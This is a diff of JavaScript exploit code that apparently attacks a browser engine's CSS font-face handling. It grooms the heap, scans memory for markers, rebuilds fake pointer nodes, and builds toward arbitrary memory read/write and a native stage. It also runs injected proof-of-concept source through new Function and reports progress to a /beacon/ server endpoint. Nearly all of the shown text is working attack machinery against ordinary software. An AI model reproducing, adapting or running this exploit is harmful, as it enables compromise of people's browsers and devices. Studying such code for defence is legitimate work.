+          const list = [vc, 0x1001b00000, 0x1000100000, 0x1000200000, 0x1000300000, 0x1001c00000, 0x1001d00000, 0x1001900000, 0x1001800000, 0x1001e00000, 0x1001f00000];
+          if (lastChunk) list.unshift(lastChunk);
+          const pages = CHUNK_SIZE / PAGE_SIZE;
+          const seenC = {};
+          for (let li = 0; li < list.length; li++) {
+            const cb3 = list[li];
+            if (!cb3 || seenC[cb3]) continue;
+            seenC[cb3] = 1;
+            send_beacon_sync('SCANCHUNK', 'cb=0x' + hex64(cb3) + '|v=0x' + hex64(v));
+            const first = cb3 === lastChunk ? lastPage : 0;
+            for (let k = 0; k < pages; k++) {
+              const pg = (first + k) % pages;
+              const pgb = cb3 + pg * PAGE_SIZE;
+              const hits = pageMarkers(pgb, v);
+              for (let hi = 0; hi < hits.length; hi++) {
+                if (exactAt(hits[hi] + 8, v2)) {
+                  lastChunk = cb3;
+                  lastPage = pg;
+                  return hits[hi];
+                }
+                send_beacon_sync('FINDMISS', 'a=0x' + hex64(hits[hi]) + '|v2=0x' + hex64(v2));
+              }
+            }
+          }
+          return 0;
+        };
+        // Self-test the page-vector oracle on a mapped page that is known to
+        // hold a matched marker (from the mask above).
+        if (bestPlan && mask.indexOf('1') >= 0) {
+          const si = mask.indexOf('1');
+          const ka = bestPlan.all_bases[si] + 20 + MARKER_OFFSET;
+          const pgb = ka - (ka % PAGE_SIZE);
+          send_beacon_sync('PGTEST', 'phase=start|si=' + si + '|addr=0x' + hex64(ka));
+          const hh = pageMarkers(pgb, STAGE_MARKERS[si]);
+          send_beacon_sync('PGTEST', 'phase=done|hits=' + hh.length + '|ok=' + (hh.indexOf(ka) >= 0 ? 1 : 0));
+        }
+        // Locate markers that did not match (the block crossed a page and the
+        // tail cells went elsewhere; may be outside the victim chunk).
+        const tailHits = [];
+        let tailNext = 0;
+        if (bestFailMi >= 0 && bestReached >= 1 && victim_table) {
+          const a0 = findMarker(STAGE_MARKERS[bestFailMi], STAGE_MARKERS_2[bestFailMi]);
+          send_beacon_sync('TAILPROBE', 'a0=0x' + hex64(a0));
+          if (a0) {
+            const base0 = a0 - 20 - MARKER_OFFSET;
+            tailHits.push(base0);
+            if (bestFailMi + 1 < 12) {
+              const an = a0 + 80;
+              if (exactAt(an, STAGE_MARKERS[bestFailMi + 1]) && exactAt(an + 8, STAGE_MARKERS_2[bestFailMi + 1])) tailNext = 1;
+            }
+          }
+        }
+      // Rebuild the pointer-bearing nodes (C and A) from the measured actual
+      // addresses. The original char arrays embedded pointers derived from
+      // the predicted plan; when the block landed elsewhere the C/A pointers
+      // are stale. The V node's pointer (packed_source-4) is plan-independent,
+      // so new C/A nodes are created bottom-up (C -> real V, A -> new C) and
+      // each is located by scanning for a unique marker.
+      const rebuild_nodes = (targetPlan, actualBases, hint) => {
+        const gb = orig_branch === 'dash' ? 6 : 0;
+        const mk1 = (i) => 0x000c0000 + i * 0x10 + 1;
+        const mk2 = (i) => 0x000d0000 + i * 0x10 + 2;
+        let frontGuess = hint || 0;
+        const findFresh = (mi) => {
+          const m1 = mk1(mi),
+            m2 = mk2(mi);
+          if (frontGuess && baseHit(m1, m2, frontGuess)) {
+            const got = frontGuess;
+            frontGuess = got + 80;
+            return got;
+          }
+          beacon('STAGE_FIND', 'mi=' + mi + '|front=0x' + hex64(frontGuess) + '|heapScan=1');
+          flush_beacons();
+          const addr = findMarker(m1, m2);
+          send_beacon_sync('FRESHPROBE', 'mi=' + mi + '|addr=0x' + hex64(addr));
+          if (addr) {
+            const cell = addr - 20 - MARKER_OFFSET;
+            frontGuess = cell + 80;
+            return cell;
+          }
+          return 0;
+        };
+        const fresh = [];
+        const newNode = (mi, kind, ptr) => {
+          const a = kind === 'c' ? graph_c_chars(ptr, mi) : graph_a_chars(ptr, mi);
+          put32(a, MARKER_OFFSET, mk1(mi));
+          put32(a, MARKER_OFFSET + 4, mk1(mi));
+          put32(a, MARKER_OFFSET + 8, mk2(mi));
+          put32(a, MARKER_OFFSET + 12, mk2(mi));
+          fresh.push(String.fromCharCode.apply(null, a));
+          return findFresh(mi);
+        };
+        const newBases = actualBases.slice();
+        let ok = true;
+        for (let k = 0; ok && k < 2; k++) {
+          const vAddr = actualBases[gb + (k === 0 ? 0 : 3)];
+          const ci = gb + (k === 0 ? 1 : 4),
+            ai = gb + (k === 0 ? 2 : 5);
+          const cBase = newNode(ci, 'c', vAddr + 20);
+          if (!cBase) {
+            ok = false;
+            break;
+          }
+          newBases[ci] = cBase;
+          const aBase = newNode(ai, 'a', cBase + 20);
+          if (!aBase) {
+            ok = false;
+            break;
+          }
+          newBases[ai] = aBase;
+        }
+        targetPlan.rebuilt = fresh;
+        if (!ok) return 0;
+        targetPlan.all_bases = newBases;
+        const bases = [],
+          payloads = [];
+        for (let i = 0; i < 6; i++) {
+          const b = newBases[gb + i];
+          bases.push(b);
+          payloads.push(b + 20);
+        }
+        targetPlan.bases = bases;
+        targetPlan.payloads = payloads;
+        targetPlan.branch = orig_branch;
+        targetPlan.graph_skip = gb;
+        targetPlan.packed_properties = targetPlan.page0 + 0xa0 + (gb === 6 ? 0x280 : 0x2d0);
+        targetPlan.packed_source = targetPlan.page0 + 0xa0 + (gb === 6 ? 0x320 : 0x370);
+        targetPlan.all_chars = plan.all_chars;
+        targetPlan.winner = plan.winner;
+        targetPlan.victim_table = plan.victim_table;
+        targetPlan.wrapper = plan.wrapper;
+        return fresh.length;
+      };
+      // Reuse a chain already baked into the original stage strings when the
+      // drift makes one valid: an A node whose CP lands on a C node whose VP
+      // lands on a V node inside the measured block, with the V's BP pointing
+      // at one of the two candidate packed-source slots.
+      const try_chain_reuse = (targetPlan, actualBases) => {
+        const chars = plan.all_chars;
+        if (!chars || chars.length !== 12) return null;
+        const idxOf = (ptr) => {
+          for (let i = 0; i < 12; i++) if (actualBases[i] && ptr === actualBases[i] + 20) return i;
+          return -1;
+        };
+        const base = targetPlan.page0 + 0xa0;
+        for (let i = 0; i < 12; i++) {
+          const a = chars[i];
+          if (read_uint32(a, 0) !== 0x100 || read_uint32(a, 4) !== 0x00100008) continue;
+          const j = idxOf(read_qword(a, 8));
+          if (j < 0) continue;
+          const b = chars[j];
+          if (read_uint32(b, 0) !== 0x74) continue;
+          const k = idxOf(read_qword(b, 8));
+          if (k < 0) continue;
+          const v = chars[k];
+          if (read_uint32(v, 0) !== 0x100 || read_uint32(v, 4) !== 20) continue;
+          const bp = read_qword(v, 8);
+          // The source dash vector address is tied to the phase branch's slot;
+          // only a chain whose V points at OUR slot is usable.
+          const wantBp = base + (orig_branch === 'dash' ? 0x320 : 0x370) - 4;
+          if (bp !== wantBp) continue;
+          return { i: i, j: j, k: k, side: orig_branch };
+        }
+        return null;
+      };
+      const adopt_chain = (targetPlan, actualBases, ch) => {
+        const base = targetPlan.page0 + 0xa0;
+        targetPlan.branch = ch.side;
+        targetPlan.graph_skip = ch.side === 'dash' ? 6 : 0;
+        targetPlan.packed_properties = base + (ch.side === 'dash' ? 0x280 : 0x2d0);
+        targetPlan.packed_source = base + (ch.side === 'dash' ? 0x320 : 0x370);
+        targetPlan.all_bases = actualBases.slice();
+        targetPlan.all_chars = plan.all_chars;
+        targetPlan.winner = plan.winner;
+        targetPlan.victim_table = plan.victim_table;
+        targetPlan.wrapper = plan.wrapper;
+        const gb = targetPlan.graph_skip;
+        const bases = [],
+          payloads = [];
+        for (let q = 0; q < 6; q++) {
+          const a = actualBases[gb + q];
+          bases.push(a);
+          payloads.push(a + 20);
+        }
+        targetPlan.bases = bases;
+        targetPlan.payloads = payloads;
+        loc[2].payload = actualBases[ch.i] + 20;
+        loc[5].payload = actualBases[ch.i] + 20;
+        single_v = ch.k;
+        return ch;
+      };
+      if (found.length !== 1) {
+        let actualBases = null;
+        if (bestPlan) {
+          actualBases = bestPlan.all_bases.slice();
+          for (let i = bestReached; i < 12; i++) actualBases[i] = 0;
+          if (bestReached === bestFailMi && tailHits.length === 1) actualBases[bestFailMi] = tailHits[0];
+          // Fill any remaining missing index: try the next cell first, else a
+          // heap-wide marker scan for that index.
+          for (let i = 0; i < 12; i++) {
+            if (actualBases[i]) continue;
+            let base = 0;
+            if (i > 0 && actualBases[i - 1]) {
+              const cand = actualBases[i - 1] + 80;
+              if (baseHit(STAGE_MARKERS[i], STAGE_MARKERS_2[i], cand)) base = cand;
+            }
+            if (!base) {
+              const addr = findMarker(STAGE_MARKERS[i], STAGE_MARKERS_2[i]);
+              if (addr) base = addr - 20 - MARKER_OFFSET;
+            }
+            if (base) actualBases[i] = base;
+          }
+        }
+        let known = 0;
+        if (actualBases) for (let i = 0; i < 12; i++) if (actualBases[i]) known++;
+        let rebuiltNodes = 0;
+        let reusedChain = null;
+        if (bestPlan && known === 12) {
+          reusedChain = try_chain_reuse(bestPlan, actualBases);
+          if (reusedChain) adopt_chain(bestPlan, actualBases, reusedChain);
+          else {
+            const hint = tailHits.length === 1 ? tailHits[0] + (tailNext ? 160 : 80) : actualBases[11] + 80;
+            rebuiltNodes = rebuild_nodes(bestPlan, actualBases, hint);
+          }
+        }
+        if (!rebuiltNodes && !reusedChain) {
+          beacon(
+            'STAGE_SCAN',
+            'best=' + bestAt + '|reached=' + bestReached + '|failMi=' + bestFailMi + '|mask=' + (mask || 'none') + '|found=' + (found.join(',') || 'none') + '|tried=' + tried + '|idx=' + idx + '|want=0x' + hex64(marker_want) + '|tail=' + (tailHits.length ? tailHits.map((x) => '0x' + hex64(x)).join(',') : 'none') + '|tailNext=' + tailNext + '|known=' + known,
+          );
+          throw new Error(
+            'STAGE_ADDRESS_VALIDATION|b=' + bestAt + ':' + bestReached + '|fmi=' + bestFailMi + '|mi=' + marker_fail + '|idx=' + idx + '|m=' + (found.join(',') || 'none'),
+          );
+        }
+        plan = bestPlan;
+        packed_properties = plan.packed_properties;
+        packed_source = plan.packed_source;
+        if (!reusedChain) for (let li = 0; li < 6; li++) loc[li].payload = plan.payloads[li];
+        beacon(
+          'STAGE_REBUILD',
+          `branch=${plan.branch}|nodes=${rebuiltNodes}|chain=${reusedChain ? reusedChain.i + ',' + reusedChain.j + ',' + reusedChain.k + ',' + reusedChain.side : 'none'}|base0=0x${hex64(plan.all_bases[0])}`,
+        );
+      } else {
+        const split = found[0].split('@');
+        const spec = split[0];
+        const linear = spec.charAt(spec.length - 1) === 'L';
+        const replanned = make_phase_plan(linear ? spec.slice(0, -1) : spec, plan.page0, Number(split[1]), linear);
+        // Carry the calibration identity (and the 12 stage byte plans) across the
+        // re-plan; only the address cells change.
+        replanned.all_chars = plan.all_chars;
+        replanned.winner = plan.winner;
+        replanned.victim_table = plan.victim_table;
+        replanned.wrapper = plan.wrapper;
+        plan = replanned;
+        const ch2 = try_chain_reuse(plan, plan.all_bases.slice());
+        let rb2 = 0;
+        if (ch2) adopt_chain(plan, plan.all_bases.slice(), ch2);
+        else rb2 = rebuild_nodes(plan, plan.all_bases.slice(), plan.all_bases[11] + 80);
+        packed_properties = plan.packed_properties;
+        packed_source = plan.packed_source;
+        if (!ch2) for (let li = 0; li < 6; li++) loc[li].payload = plan.payloads[li];
+        beacon(
+          'STAGE_REPLAN',
+          `branch=${plan.branch}|linear=${linear ? 1 : 0}|idx=${idx}|planIdx=${split[1]}|delta=${Number(split[1]) - oldPlanIdx}|mi=${marker_fail}|base=0x${hex64(plan.alloc_base)}|rebuilt=${rb2}|chain=${ch2 ? ch2.i + ',' + ch2.j + ',' + ch2.k + ',' + ch2.side : 'none'}`,
+        );
+      }
+      }
     }
     beacon(
       'STAGE_VALIDATE',
       `branch=${plan.branch}|checks=72|V1=0x${hex64(loc[0].payload)}|C1=0x${hex64(loc[1].payload)}|A1=0x${hex64(loc[2].payload)}|V2=0x${hex64(loc[3].payload)}|C2=0x${hex64(loc[4].payload)}|A2=0x${hex64(loc[5].payload)}|emitBeacon=0x${hex64(packed_source - 4)}`,
     );
 
+    send_beacon_sync('STAGE_PRE_DECODE', `branch=${plan.branch}|orig=${orig_branch}|ptr=0x${hex64(loc[2].payload)}|ps=0x${hex64(packed_source)}|pp=0x${hex64(packed_properties)}`);
     put64(winner_view, PROPERTY_POINTER_OFFSET, loc[2].payload);
     put64(winner_view, PROPERTY_TAG_OFFSET, 0);
     display_1 = true;
     decoded_1 = decode_css_string(String(target.display));
+    send_beacon_sync('STAGE_DEC1', 'len=' + (decoded_1 ? decoded_1.length : -1));
     weak_ref = decoded_1 && decoded_1.length === 16 ? read_uint32(decoded_1, 0) : 0;
     weak_face = decoded_1 && decoded_1.length === 16 ? read_qword(decoded_1, 8) : 0;
     if (weak_ref < 1 || weak_ref > 0x100000 || weak_face < 0x1000000000 || weak_face > 0x1002000000 || weak_face % 8 !== 0)
@@ -1379,10 +1954,11 @@ function run_preplaced_graph(idx, plan) {
       let stable = stage_strings.length === before.length;
       for (let si = 0; stable && si < stage_strings.length; si++) {
         const now = string_bytes(stage_strings[si]);
-        if (si === plan.graph_skip && display_1) {
+        if (si === (single_v >= 0 ? single_v : plan.graph_skip) && display_1) {
           v_cached_1 = only_v_cached_bit_changed(before[si], now);
           stable = v_cached_1 || bytes_equal(before[si], now);
-        } else if (si === plan.graph_skip + 3 && display_2) {
+          if (single_v >= 0) v_cached_2 = v_cached_1;
+        } else if (si === (single_v >= 0 ? -1 : plan.graph_skip + 3) && display_2) {
           v_cached_2 = only_v_cached_bit_changed(before[si], now);
           stable = v_cached_2 || bytes_equal(before[si], now);
         } else stable = bytes_equal(before[si], now);
@@ -1429,6 +2005,7 @@ function run_preplaced_graph(idx, plan) {
     'PACKED_SELF_READ',
     `branch=${plan.branch}|idx=${idx}|weakTarget=0x${hex64(read_target_1)}|backingTarget=0x${hex64(read_target_2)}|backing=0x${hex64(backing)}|markerTarget=0x${hex64(read_target_3)}|markerExpected=${marker_expected ? hex_bytes(marker_expected) : 'none'}|markerRead=${decoded_3 ? hex_bytes(decoded_3) : 'decode-fail'}|packedA=0x${hex64(backing + PACK_NODE_A)}|packedRestored=${packed_restored ? 1 : 0}|checks=72|faceCleanup=1|cacheEntryRetained=1|oneLoadOnly=1`,
   );
+  flush_beacons();
   if (cleanup_error) {
     verdict('PACKED_CLEANUP_EXCEPTION_SAFE|' + String(cleanup_error.message || cleanup_error.name).slice(0, 100), 'fail');
     return;
@@ -1455,6 +2032,7 @@ function run_preplaced_graph(idx, plan) {
     verdict('PACKED_MARKER_MISMATCH|expected=' + hex_bytes(marker_expected) + '|read=' + hex_bytes(decoded_3), 'fail');
     return;
   }
+  release_spray_memory(properties_context);
   boot_native_stage({
     backing: backing,
     weak_face: weak_face,
@@ -1469,6 +2047,7 @@ function run_preplaced_graph(idx, plan) {
 
 //#region Entry
 function beacon(tag, data) {
+  if (typeof poc_status_from_beacon === 'function') poc_status_from_beacon(tag, data);
   if (beacon_count >= BEACON_CAPACITY) return;
 
   BEACON_TAGS[beacon_count] = tag;
@@ -1476,13 +2055,167 @@ function beacon(tag, data) {
   beacon_count++;
 }
 
+// sendBeacon is asynchronous: a renderer crash can discard beacons that were
+// queued but not yet handed to the network process. For the few phase markers
+// that localize a crash (and the probe verdicts) use a synchronous POST so the
+// marker is on the server before execution continues.
+const SYNC_BEACON_TAGS = {
+  STACK_CAPTURED: 1,
+  POC_RESULT: 1,
+  POC_DONE: 1,
+  VERDICT: 1,
+  POC: 1,
+  P298: 1,
+  P299: 1,
+  P300: 1,
+  P301: 1,
+  P302: 1,
+  P304: 1,
+  P305: 1,
+  P306: 1,
+  P307: 1,
+  P308: 1,
+  P309: 1,
+  P311: 1,
+  P312: 1,
+  P313: 1,
+  P314: 1,
+  P315: 1,
+  P316: 1,
+  P318: 1,
+  P319: 1,
+  P320: 1,
+  P321: 1,
+  P322: 1,
+  P323: 1,
+  P324: 1,
+  P325: 1,
+  P326: 1,
+  P327: 1,
+  P328: 1,
+  P329: 1,
+  P330: 1,
+  P331: 1,
+  P332: 1,
+  P333: 1,
+  P334: 1,
+  P335: 1,
+  P336: 1,
+  P337: 1,
+  P338: 1,
+  P339: 1,
+  P340: 1,
+  P341: 1,
+  P342: 1,
+  P343: 1,
+  P344: 1,
+  P345: 1,
+  P346: 1,
+  P347: 1,
+  P348: 1,
+  P349: 1,
+  P350: 1,
+  P351: 1,
+  P352: 1,
+  P353: 1,
+  P354: 1,
+  P355: 1,
+  P356: 1,
+  P357: 1,
+  P358: 1,
+  P359: 1,
+  P360: 1,
+  P361: 1,
+  P362: 1,
+  P363: 1,
+  P364: 1,
+  P365: 1,
+  P366: 1,
+  P367: 1,
+  P368: 1,
+  P369: 1,
+  P370: 1,
+  P371: 1,
+  P372: 1,
+  P373: 1,
+  P374: 1,
+  P375: 1,
+  P376: 1,
+  P377: 1,
+  P378: 1,
+  P379: 1,
+  P380: 1,
+  P381: 1,
+  P382: 1,
+  P383: 1,
+  P384: 1,
+  P385: 1,
+  P386: 1,
+  P387: 1,
+  P388: 1,
+  P389: 1,
+  P390: 1,
+  P391: 1,
+  P392: 1,
+  P393: 1,
+  P394: 1,
+  P395: 1,
+  P396: 1,
+  P397: 1,
+  P398: 1,
+  P399: 1,
+  P400: 1,
+  P401: 1,
+  P402: 1,
+  P403: 1,
+  P404: 1,
+  P405: 1,
+  P406: 1,
+  P407: 1,
+  P408: 1,
+  P410: 1,
+  P411: 1,
+  P412: 1,
+  P413: 1,
+  P414: 1,
+  P415: 1,
+  P416: 1,
+  P417: 1,
+  P418: 1,
+  P419: 1,
+  P420: 1,
+  P421: 1,
+  P422: 1,
+  P416: 1,
+  P417: 1,
+  P418: 1,
+  P419: 1,
+  P420: 1,
+  P421: 1,
+  P422: 1,
+};
+
+function send_beacon_sync(tag, data) {
+  try {
+    const xhr = new XMLHttpRequest();
+    xhr.open('POST', `/beacon/${tag}`, false);
+    xhr.send(typeof data === 'string' ? data : String(data));
+  } catch (error) {}
+}
+
 function flush_beacons() {
   const count = beacon_count;
   beacon_count = 0;
 
   for (let i = 0; i < count; i++) {
+    const tag = BEACON_TAGS[i];
+    const data = BEACON_DATA[i];
+    if (SYNC_BEACON_TAGS[tag]) {
+      send_beacon_sync(tag, data);
+      continue;
+    }
     try {
-      navigator.sendBeacon(`/beacon/${BEACON_TAGS[i]}`, BEACON_DATA[i]);
+      navigator.sendBeacon(`/beacon/${tag}`, data);
     } catch (error) {}
   }
 }
@@ -1563,6 +2296,38 @@ function start_exploit() {
       verdict('INCONCLUSIVE_NO_TRIGGER|then=' + then_getter_fired + '|resolved=' + resolved, 'fail');
     }
   }, 20000);
+}
+
+function compile_poc_source() {
+  const source = globalThis.POC_SOURCE;
+  if (typeof source !== 'string' || !source) return false;
+  try {
+    const factory = new Function(
+      source +
+        '\n;globalThis.poc_prepare=typeof poc_prepare==="function"?poc_prepare:undefined;' +
+        'globalThis.poc_run=typeof poc_run==="function"?poc_run:undefined;' +
+        'globalThis.poc_done=typeof poc_done==="function"?poc_done:undefined;' +
+        'globalThis.poc_finish=typeof poc_finish==="function"?poc_finish:undefined;',
+    );
+    factory();
+  } catch (e) {
+    return false;
+  }
+  return typeof poc_run === 'function';
+}
+
+function pin_fake_object() {
+  if (!winner_view || !target || !arw_handoff) return false;
+  try {
+    // Keep an engine Ref on the fake CSSFontFace so its destructor cannot run
+    // and bmalloc cannot reuse the 0xC0 carrier under the later POC load.
+    configure_map_face(arw_handoff.packed_properties);
+    put32(winner_view, FACE_REF_OFFSET, 0x40000000);
+    font_sets[2].add(target);
+    return true;
+  } catch (e) {
+    return false;
+  }
 }
 
 async function arw_main() {
